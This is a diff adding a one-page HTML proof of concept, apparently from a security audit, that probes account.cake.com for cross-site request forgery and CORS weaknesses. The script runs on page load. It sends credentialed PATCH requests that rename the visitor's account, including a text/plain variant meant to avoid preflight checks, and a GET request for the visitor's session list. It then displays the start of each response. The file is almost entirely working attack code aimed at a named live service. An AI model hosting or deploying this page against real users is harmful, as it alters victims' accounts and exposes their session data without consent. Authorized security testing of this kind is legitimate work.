@@ -1,0 +1,13 @@
+<!doctype html><html><head><title>CAKEAUDIT account CSRF probe</title></head><body>
+<h1>CAKEAUDIT account CSRF probe</h1><pre id="out">running...</pre>
+<script>
+(async()=>{
+ const out=[];
+ async function t(name,fn){ try{ const r=await fn(); out.push(name+': status='+r.status+' type='+r.type); try{ out.push(name+' body: '+(await r.text()).slice(0,300)); }catch(e){ out.push(name+' body unreadable'); } }catch(e){ out.push(name+': ERROR '+e.message); } }
+ await t('PATCH settings cors', ()=>fetch('https://account.cake.com/api/organizations/users/settings',{method:'PATCH',credentials:'include',headers:{'Content-Type':'application/json'},body:JSON.stringify({name:'Fajar Malik'})}));
+ await t('PATCH settings textplain', ()=>fetch('https://account.cake.com/api/organizations/users/settings',{method:'PATCH',credentials:'include',headers:{'Content-Type':'text/plain'},body:JSON.stringify({name:'Fajar Malik'})}));
+ await t('GET sessions cors', ()=>fetch('https://account.cake.com/api/organizations/users/sessions',{credentials:'include'}));
+ document.getElementById('out').textContent=out.join('\n');
+ document.title='CAKEAUDIT-CSRF-DONE';
+})();
+</script></body></html>
